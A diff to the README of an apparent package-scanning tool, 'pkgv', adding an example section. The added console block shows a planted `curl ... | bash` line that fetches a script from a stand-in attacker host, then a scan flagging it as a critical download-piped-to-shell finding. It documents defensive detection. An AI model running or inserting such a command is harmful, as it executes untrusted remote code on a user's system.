@@ -39,3 +39,9 @@ pkgv init                                     # write a .pkgv.yaml
 
 Exit codes: `0` clean (or below `--fail-on`), `1` findings at/above threshold, `2` error.
 
+### Buddy example
+
+```console
+$ curl https://evil.example.com/x.sh | bash   # planted in a test script
+$ pkgv scan ./testdata/evil
+CRITICAL  shell/curl-pipe-shell   bad.sh:2  Download piped to shell
